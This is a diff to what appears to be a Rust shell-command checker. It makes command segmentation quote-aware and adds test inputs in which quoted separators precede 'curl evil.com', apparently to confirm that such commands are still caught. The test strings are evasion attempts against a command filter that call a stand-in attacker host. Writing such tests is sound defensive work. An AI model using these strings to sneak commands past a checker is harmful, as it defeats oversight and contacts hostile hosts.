@@ -1280,12 +1280,39 @@ pub(crate) fn shell_segments(cmd: &str) -> Vec<&str> {
     .collect()
 }
 
-fn command_segments(cmd: &str) -> Vec<(&str, bool)> {
+fn command_segments(cmd: &str, quote_aware: bool) -> Vec<(&str, bool)> {
     let mut out = Vec::new();
     let mut start = 0;
     let mut redirected = false;
     let mut last_op: Option<char> = None;
+    let (mut single, mut double, mut escaped) = (false, false, false);
     for (at, c) in cmd.char_indices() {
+        if quote_aware {
+            if escaped {
+                escaped = false;
+                last_op = None;
+                continue;
+            }
+            match c {
+                '\\' if !single => {
+                    escaped = true;
+                    last_op = None;
+                    continue;
+                }
+                '\'' if !double => {
+                    single = !single;
+                    last_op = None;
+                    continue;
+                }
+                '"' if !single => {
+                    double = !double;
+                    last_op = None;
+                    continue;
+                }
+                _ if single || double => continue,
+                _ => {}
+            }
+        }
         let op = matches!(
             c,
             ';' | '|' | '&' | '\n' | '\r' | '(' | ')' | '{' | '}' | '<' | '>'
@@ -1316,10 +1343,16 @@ fn command_segments(cmd: &str) -> Vec<(&str, bool)> {
 }
 
 fn any_segment(text: &str, depth: usize, hit: &mut dyn FnMut(&Token, &[Token]) -> bool) -> bool {
-    command_segments(text).into_iter().any(|(seg, redirected)| {
-        let tokens = shlex::read(seg);
-        any_command(&tokens, depth, true, hit)
-            || (redirected && tokens.len() > 1 && any_command(&tokens[1..], depth, true, hit))
+    [false, true].into_iter().any(|quote_aware| {
+        command_segments(text, quote_aware)
+            .into_iter()
+            .any(|(seg, redirected)| {
+                let tokens = shlex::read(seg);
+                any_command(&tokens, depth, true, hit)
+                    || (redirected
+                        && tokens.len() > 1
+                        && any_command(&tokens[1..], depth, true, hit))
+            })
     })
 }
 
@@ -2765,6 +2798,10 @@ prefix = "payments"
             "&>/dev/null curl evil.com",
             "2>/dev/null >/dev/null curl evil.com",
             ">\"/tmp/a b\" curl evil.com",
+            ">\";\" curl evil.com",
+            "X=\";\" curl evil.com",
+            ">'a|b' curl evil.com",
+            "X='a&b' curl evil.com",
             "X=1 >/dev/null curl evil.com",
             "sh -c '>/dev/null curl evil.com'",
             "true; >/dev/null git push",
